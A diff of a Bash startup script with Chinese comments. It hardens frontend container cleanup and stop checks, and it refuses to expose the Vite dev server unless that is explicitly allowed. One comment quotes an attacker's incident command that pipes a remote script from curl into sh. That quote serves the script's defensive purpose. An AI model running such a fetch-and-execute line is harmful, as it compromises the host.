@@ -656,10 +656,11 @@ start_frontend_docker() {
     fi
     write_frontend_docker_conf "$backend_port" || return 1
 
-    # 同名残留容器（上次未正常收尾/手工 docker run 过）: 先清掉，避免名字冲突
-    if docker container inspect "$FRONTEND_DOCKER_CONTAINER" >/dev/null 2>&1; then
-        log_warn "清理同名容器 $FRONTEND_DOCKER_CONTAINER"
-        docker rm -f "$FRONTEND_DOCKER_CONTAINER" >/dev/null 2>&1
+    # 残留收口：同名容器（上次未正常收尾）或占着前端端口的容器（手工 docker run 的名字不同）：
+    # 不清掉的话 docker run 会因名字冲突/端口占用失败，或新容器起不来而旧容器继续对外服务。
+    if ! remove_frontend_container "$FRONTEND_PORT"; then
+        log_error "旧前端容器未能删除，先手工处理后再启动（docker ps / docker rm -f <name>）"
+        return 1
     fi
 
     log_info "启动 frontend 容器 ($FRONTEND_DOCKER_IMAGE, ${FRONTEND_HOST}:${FRONTEND_PORT}, static/docker)"
@@ -692,7 +693,11 @@ start_frontend_docker() {
     if [ -z "$ok" ]; then
         log_error "frontend(docker) 探活失败: ${wait_max}s 内 ${probe_host}:${FRONTEND_PORT} 不响应"
         docker logs --tail 40 "$FRONTEND_DOCKER_CONTAINER" 2>&1 | sed 's/^/    /'
-        docker rm -f "$FRONTEND_DOCKER_CONTAINER" >/dev/null 2>&1
+        # 回滚同样走统一收口（删后核验）：删不掉就留了半态，必须显式报错而不是假装回滚成功
+        if ! remove_frontend_container "$FRONTEND_PORT"; then
+            log_error "失败的容器未能自动删除：先手工 docker ps / docker rm -f <容器名> 再重跑"
+            return 1
+        fi
         log_warn "已删除失败的容器；按上方日志修复后重跑 ./start-all.sh frontend -d"
         return 1
     fi
@@ -779,11 +784,21 @@ start_frontend() {
         return $?
     fi
 
-    # 显式告知暴露面：dev server 对网络可达就是被利用的那个配置（不得静默）
+    # dev server 网络可达 = 已知 RCE 面，且已被实际利用（线上事故：攻击者经可达的
+    # vite dev server 执行 `/bin/sh -c "curl .../vite1201.js | sh"`）。只告警不够——
+    # 告警被忽略后就是一次入侵，所以默认直接拒绝；本机调试确需暴露时才显式 ACK。
     if [ "$FRONTEND_HOST" != "127.0.0.1" ] && [ "$FRONTEND_HOST" != "localhost" ]; then
-        log_warn "FRONTEND_MODE=dev 且绑定 $FRONTEND_HOST：Vite dev server 已对网络暴露（源码直出 + 已知 RCE 面）"
-        log_warn "  服务器部署请改 FRONTEND_MODE=static（构建产物 + 静态服务器），并关掉对外端口"
+        if [ "${ADH_ALLOW_DEV_EXPOSURE:-0}" != "1" ]; then
+            log_error "拒绝以 dev 模式绑定 $FRONTEND_HOST：Vite dev server 对外可达即 RCE 面（源码直出 + 任意命令执行）"
+            log_error "  服务器/生产部署：.env 改 FRONTEND_MODE=static（构建产物 + nginx/docker 托管），并关掉对外端口"
+            log_error "  本机联调确需暴露：显式 ADH_ALLOW_DEV_EXPOSURE=1 再启动（自担风险，勿用于线上）"
+            return 1
+        fi
+        log_warn "FRONTEND_MODE=dev + FRONTEND_HOST=$FRONTEND_HOST（已显式放行）：dev server 对网络暴露，等同于交出执行权"
     fi
+    # 即使绑回环，被前置反向代理（nginx/云 LB）转发到公网也等价于对外暴露——
+    # 线上事故形态就是 dev server 躲在反代后面被打。dev 只用于本机开发。
+    log_warn "FRONTEND_MODE=dev 仅供本机开发：若本机对外提供前端服务（有前置反代/公网 IP），停止并用 FRONTEND_MODE=static"
 
     log_info "启动 frontend (dev, ${FRONTEND_HOST}:${FRONTEND_PORT})..."
 
@@ -871,24 +886,23 @@ cleanup_frontend_static() {
     return 0
 }
 
-# docker 形态的收尾：容器按名字锚定，rm -f 一步到位。
+# docker 形态的收尾：删除+核验统一在 frontend_port.sh 的 remove_frontend_container
+# （容器名 → 监听端口反查 → 删后核验），本文件不再自己拼 docker rm。
 # 不能只 kill 容器主进程：容器带了 --restart 策略，kill 完会被 docker 重新拉起。
 cleanup_frontend_docker() {
-    command -v docker >/dev/null 2>&1 || return 0
-    if docker container inspect "$FRONTEND_DOCKER_CONTAINER" >/dev/null 2>&1; then
-        docker rm -f "$FRONTEND_DOCKER_CONTAINER" >/dev/null 2>&1
-    fi
-    return 0
+    remove_frontend_container "$FRONTEND_PORT"
 }
 
 stop_frontend() {
     local name="frontend"
     local pid_file="$PID_DIR/${name}.pid"
+    local docker_failed=0
 
     # static/nginx 先按配置收尾，避免只杀到 worker 导致 master 继续拉起；
-    # static/docker 按容器名收口（kill 主进程会被 --restart 策略拉起）
+    # static/docker 由 frontend_port.sh 统一收口（固定名字 → 监听端口反查 → 删后核验），
+    # 删不掉时 docker_failed=1，绝不再打印“已停止”。
     cleanup_frontend_static
-    cleanup_frontend_docker
+    cleanup_frontend_docker || docker_failed=1
 
     # 尝试从 PID 文件停止
     if [ -f "$pid_file" ]; then
@@ -900,24 +914,31 @@ stop_frontend() {
             if kill -0 "$pid" 2>/dev/null; then
                 kill -9 "$pid" 2>/dev/null
             fi
-            rm -f "$pid_file"
-            echo -e "  ${GREEN}${name} 已停止${NC}"
-            return 0
         fi
         rm -f "$pid_file"
+    else
+        # PID 文件不存在时，通过端口查找进程
+        local vite_pid=$(find_listen_pid "$FRONTEND_PORT")
+        if [ -n "$vite_pid" ]; then
+            echo -e "  停止 ${name} (PID: $vite_pid, 通过端口发现)..."
+            kill "$vite_pid" 2>/dev/null
+            sleep 2
+            if kill -0 "$vite_pid" 2>/dev/null; then
+                kill -9 "$vite_pid" 2>/dev/null
+            fi
+        fi
     fi
 
-    # PID 文件不存在时，通过端口查找进程
-    local vite_pid=$(find_listen_pid "$FRONTEND_PORT")
-    if [ -n "$vite_pid" ]; then
-        echo -e "  停止 ${name} (PID: $vite_pid, 通过端口发现)..."
-        kill "$vite_pid" 2>/dev/null
-        sleep 2
-        if kill -0 "$vite_pid" 2>/dev/null; then
-            kill -9 "$vite_pid" 2>/dev/null
-        fi
-        echo -e "  ${GREEN}${name} 已停止${NC}"
+    # 终止后核验：容器没删掉、或端口仍被监听，都是“没停掉”（--restart 会把被杀的主进程拉回来）
+    if [ "$docker_failed" = "1" ]; then
+        echo -e "  ${RED}${name} 未能停止：前端容器删除失败（见上方告警）${NC}"
+        return 1
     fi
+    if lsof -i :"$FRONTEND_PORT" -sTCP:LISTEN -t >/dev/null 2>&1; then
+        echo -e "  ${RED}${name} 未能停止：端口 ${FRONTEND_PORT} 仍被监听${NC}"
+        return 1
+    fi
+    echo -e "  ${GREEN}${name} 已停止${NC}"
 }
 
 # ═══════════════════════════════════════════════════════════════
